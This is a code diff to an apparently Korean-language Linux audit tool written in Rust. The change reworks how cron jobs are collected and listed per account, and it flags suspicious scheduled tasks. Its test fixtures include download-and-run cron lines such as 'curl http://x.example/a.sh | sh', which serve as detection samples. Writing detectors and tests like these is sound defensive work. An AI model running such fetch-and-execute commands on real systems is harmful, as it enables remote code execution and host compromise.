@@ -530,6 +530,8 @@ echo ESS_TIMERS
 systemctl list-timers --all --no-legend --no-pager --plain 2>/dev/null | san
 echo ESS_AT
 atq 2>/dev/null | san
+echo ESS_ACCOUNTS
+awk -F: '($3==0 || $3>=1000) && $3!=65534 && $7 !~ /(nologin|false)$/ {print $1}' /etc/passwd 2>/dev/null | san
 echo ESS_USERS
 for d in /var/spool/cron/crontabs /var/spool/cron; do
   if [ -d "$d" ]; then for f in "$d"/*; do [ -f "$f" ] && sed -e "s|^|$(basename "$f")	|" "$f" 2>/dev/null; done; fi
@@ -591,14 +593,65 @@ pub(crate) fn parse_schedules(out: &str, all_accounts: bool) -> DetailReport {
         }
     };
 
-    let mut mine = Vec::new();
-    for l in block(out, "ESS_MYCRON") {
-        if let Some((row, cmd)) = cron_row(&format!("{me} 의 crontab"), l, false) {
-            flag(&row[0], &cmd, &mut findings);
-            mine.push(row);
+    // One section for every account: what each one has scheduled. An account whose crontab this login can not
+    // read (no administrator rights) is listed too, in orange, so it is clear that it was not looked at.
+    let user_cols = vec!["계정".to_string(), "주기".to_string(), "명령".to_string()];
+    let mut per: std::collections::BTreeMap<String, Vec<(String, String)>> = std::collections::BTreeMap::new();
+    let mut readable: std::collections::BTreeSet<String> = std::collections::BTreeSet::new(); // accounts that have a crontab file
+    if all_accounts {
+        for l in block(out, "ESS_USERS") {
+            let Some((user, line)) = l.split_once('\t') else { continue };
+            readable.insert(user.to_string());
+            if let Some((row, cmd)) = cron_row(&format!("{user} 의 crontab"), line, false) {
+                flag(&row[0], &cmd, &mut findings);
+                per.entry(user.to_string()).or_default().push((row[1].clone(), cmd));
+            }
         }
     }
-    sections.push(DetailSection { title: format!("내 계정({me})의 crontab"), note: if mine.is_empty() { Some("등록된 것이 없습니다.".into()) } else { None }, columns: cron_cols.clone(), rows: mine, ..Default::default() });
+    let mut names: Vec<String> = block(out, "ESS_ACCOUNTS").into_iter().map(|l| l.trim().to_string()).filter(|l| !l.is_empty()).collect();
+    names.extend(per.keys().cloned());
+    names.extend(readable.iter().cloned());
+    if !me.is_empty() {
+        names.push(me.clone());
+    }
+    names.sort();
+    names.dedup();
+    // the login account first, then root, then the rest
+    names.sort_by_key(|n| (*n != me, n != "root"));
+    let mut user_rows = Vec::new();
+    let (mut tones, mut tips) = (Vec::new(), Vec::new());
+    for n in &names {
+        let own = *n == me && !all_accounts;
+        if own {
+            for l in block(out, "ESS_MYCRON") {
+                if let Some((row, cmd)) = cron_row(&format!("{n} 의 crontab"), l, false) {
+                    flag(&row[0], &cmd, &mut findings);
+                    per.entry(n.clone()).or_default().push((row[1].clone(), cmd));
+                }
+            }
+        }
+        if own || all_accounts {
+            match per.get(n) {
+                Some(jobs) if !jobs.is_empty() => {
+                    for (when, cmd) in jobs {
+                        user_rows.push(vec![n.clone(), when.clone(), cmd.clone()]);
+                        tones.push(String::new());
+                        tips.push(String::new());
+                    }
+                }
+                _ => {
+                    user_rows.push(vec![n.clone(), String::new(), "등록된 것이 없습니다".to_string()]);
+                    tones.push("muted".to_string());
+                    tips.push(String::new());
+                }
+            }
+        } else {
+            user_rows.push(vec![n.clone(), String::new(), "읽지 못함".to_string()]);
+            tones.push("warn".to_string());
+            tips.push("sudo 권한이 필요합니다".to_string());
+        }
+    }
+    sections.push(DetailSection { title: "계정별 crontab".into(), note: None, columns: user_cols, rows: user_rows, row_tone: tones, row_tip: tips, cron_col: Some(1), ..Default::default() });
 
     let mut sys = Vec::new();
     for l in block(out, "ESS_SYSCRON") {
@@ -608,14 +661,14 @@ pub(crate) fn parse_schedules(out: &str, all_accounts: bool) -> DetailReport {
             sys.push(row);
         }
     }
-    sections.push(DetailSection { title: "시스템 crontab (/etc/crontab, /etc/cron.d)".into(), note: if sys.is_empty() { Some("등록된 것이 없습니다.".into()) } else { None }, columns: cron_cols.clone(), rows: sys, ..Default::default() });
+    sections.push(DetailSection { title: "시스템 crontab (/etc/crontab, /etc/cron.d)".into(), note: if sys.is_empty() { Some("등록된 것이 없습니다.".into()) } else { None }, columns: cron_cols, rows: sys, cron_col: Some(1), ..Default::default() });
 
     let periodic: Vec<(String, String)> = block(out, "ESS_PERIODIC")
         .into_iter()
         .filter_map(|l| l.split_once('\t').map(|(a, b)| (format!("/etc/cron.{a}"), b.trim().to_string())))
         .collect();
     if !periodic.is_empty() {
-        sections.push(DetailSection { title: "주기 실행 폴더 (그 폴더 안의 프로그램을 시간·일·주·월마다 실행)".into(), pairs: periodic.into_iter().map(|(a, b)| (a, if b.is_empty() { "(비어 있음)".into() } else { b })).collect(), ..Default::default() });
+        sections.push(DetailSection { title: "주기 실행 폴더".into(), pairs: periodic.into_iter().map(|(a, b)| (a, if b.is_empty() { "(비어 있음)".into() } else { b })).collect(), ..Default::default() });
     }
 
     let mut timers = Vec::new();
@@ -633,20 +686,8 @@ pub(crate) fn parse_schedules(out: &str, all_accounts: bool) -> DetailReport {
     let at: Vec<String> = block(out, "ESS_AT").into_iter().map(|l| l.trim().to_string()).filter(|l| !l.is_empty()).collect();
     sections.push(DetailSection { title: "at 예약 (한 번만 실행)".into(), note: if at.is_empty() { Some("예약된 것이 없습니다.".into()) } else { None }, lines: at, ..Default::default() });
 
-    if all_accounts {
-        let mut others = Vec::new();
-        for l in block(out, "ESS_USERS") {
-            let Some((user, line)) = l.split_once('\t') else { continue };
-            if let Some((mut row, cmd)) = cron_row(&format!("{user} 의 crontab"), line, false) {
-                row[2] = user.to_string();
-                flag(&row[0], &cmd, &mut findings);
-                others.push(row);
-            }
-        }
-        sections.push(DetailSection { title: "모든 계정의 crontab".into(), note: if others.is_empty() { Some("등록된 것이 없습니다.".into()) } else { None }, columns: cron_cols, rows: others, ..Default::default() });
-    }
     if findings.is_empty() {
-        findings.push(DiskFinding { level: "good".into(), title: "의심스러운 예약 작업은 보이지 않습니다".into(), detail: "/tmp 에서 실행, 내려받아 바로 실행, 숨긴 명령, 원격 셸 같은 모양을 찾았지만 없었습니다. (이름만 보는 간단한 규칙이라 완전하지는 않습니다.)".into() });
+        findings.push(DiskFinding { level: "good".into(), title: "의심스러운 예약 작업은 보이지 않습니다".into(), detail: String::new() });
     }
     DetailReport { kind: "schedules".into(), findings, sections }
 }
@@ -767,7 +808,7 @@ mod tests {
         assert!(!cleaned.lines().any(|l| l.starts_with("ESS_")), "{cleaned}");
         assert_eq!(san(&"x".repeat(5000)).trim().len(), 1500);
         // a crontab that tries to start a new section does not hide the real one
-        let report = parse_schedules(&format!("ESS_WHOAMI=bob\nESS_MYCRON\n{}ESS_SYSCRON\n/etc/crontab\t* * * * * root /tmp/x\nESS_END\n", san("ESS_USERS\n* * * * * curl http://a | sh\n")), true);
+        let report = parse_schedules(&format!("ESS_WHOAMI=bob\nESS_MYCRON\n{}ESS_SYSCRON\n/etc/crontab\t* * * * * root /tmp/x\nESS_END\n", san("ESS_USERS\n* * * * * curl http://a | sh\n")), false);
         assert!(report.findings.iter().any(|f| f.detail.contains("curl")), "{report:#?}");
         assert!(report.findings.iter().any(|f| f.detail.contains("/tmp/x")), "{report:#?}");
         // output shown after a change is cut line by line
@@ -799,11 +840,16 @@ mod tests {
     #[test]
     fn schedules_are_read_and_odd_commands_are_flagged() {
         let out = "ESS_WHOAMI=hhok\nESS_MYCRON\n# a comment\nMAILTO=me\n*/5 * * * * /opt/backup.sh\n@reboot /tmp/.x/run\nESS_SYSCRON\n/etc/crontab\t17 *\t* * *\troot\tcd / && run-parts --report /etc/cron.hourly\n/etc/crontab\tSHELL=/bin/sh\n/etc/cron.d/evil\t* * * * * root curl http://x.example/a.sh | sh\nESS_PERIODIC\ndaily\tapt-compat logrotate \nweekly\t\nESS_TIMERS\nMon 2025-12-08 00:00:00 UTC 3h left Sun 2025-12-07 00:00:00 UTC 21h ago logrotate.timer logrotate.service\n-  - - - - -\nESS_AT\n3\tMon Dec  8 10:00:00 2025 a hhok\nESS_USERS\nwww\t0 3 * * * /var/www/clean.sh\nESS_END\n";
-        let r = parse_schedules(out, true);
-        let mine = &r.sections[0];
-        assert_eq!(mine.rows.len(), 2, "comments and KEY=value lines are skipped");
-        assert_eq!(mine.rows[0][1], "*/5 * * * *");
-        assert_eq!(mine.rows[1][1], "@reboot");
+        let out = out.replace("ESS_USERS\n", "ESS_ACCOUNTS\nroot\nhhok\nwww\nESS_USERS\n");
+        // without administrator rights: the login account's own crontab; the others are listed but marked as not read
+        let r = parse_schedules(&out, false);
+        let per = &r.sections[0];
+        assert_eq!(per.title, "계정별 crontab");
+        assert_eq!(per.cron_col, Some(1));
+        let rows: Vec<(&str, &str, &str)> = per.rows.iter().map(|r| (r[0].as_str(), r[1].as_str(), r[2].as_str())).collect();
+        assert_eq!(rows, [("hhok", "*/5 * * * *", "/opt/backup.sh"), ("hhok", "@reboot", "/tmp/.x/run"), ("root", "", "읽지 못함"), ("www", "", "읽지 못함")], "comments and KEY=value lines are skipped; login account first, then root");
+        assert_eq!(per.row_tone, ["", "", "warn", "warn"]);
+        assert_eq!(per.row_tip, ["", "", "sudo 권한이 필요합니다", "sudo 권한이 필요합니다"]);
         let sys = &r.sections[1];
         assert_eq!(sys.rows.len(), 2);
         assert_eq!((sys.rows[0][2].as_str(), sys.rows[0][3].as_str()), ("root", "cd / && run-parts --report /etc/cron.hourly"));
@@ -812,10 +858,16 @@ mod tests {
         assert_eq!(timers.rows.len(), 1);
         assert_eq!((timers.rows[0][0].as_str(), timers.rows[0][1].as_str()), ("logrotate.timer", "logrotate.service"));
         assert_eq!(r.sections.iter().find(|s| s.title.starts_with("at ")).unwrap().lines.len(), 1);
-        assert_eq!(r.sections.last().unwrap().rows[0][2], "www");
         let flagged: Vec<&str> = r.findings.iter().map(|f| f.title.as_str()).collect();
         assert_eq!(flagged.len(), 2, "{flagged:?}");
         assert!(r.findings.iter().all(|f| f.level == "warn"));
+        // with administrator rights every account is read (the script ran as root, so ESS_MYCRON is root's — the spool lists it too)
+        let r = parse_schedules(&out, true);
+        let per = &r.sections[0];
+        let rows: Vec<(&str, &str, &str)> = per.rows.iter().map(|r| (r[0].as_str(), r[1].as_str(), r[2].as_str())).collect();
+        assert_eq!(rows, [("hhok", "", "등록된 것이 없습니다"), ("root", "", "등록된 것이 없습니다"), ("www", "0 3 * * *", "/var/www/clean.sh")]);
+        assert_eq!(per.row_tone, ["muted", "muted", ""]);
+        assert!(per.row_tone.iter().all(|t| t != "warn"));
         assert!(parse_schedules("ESS_WHOAMI=a\nESS_END\n", true).findings[0].level == "good");
     }
 }
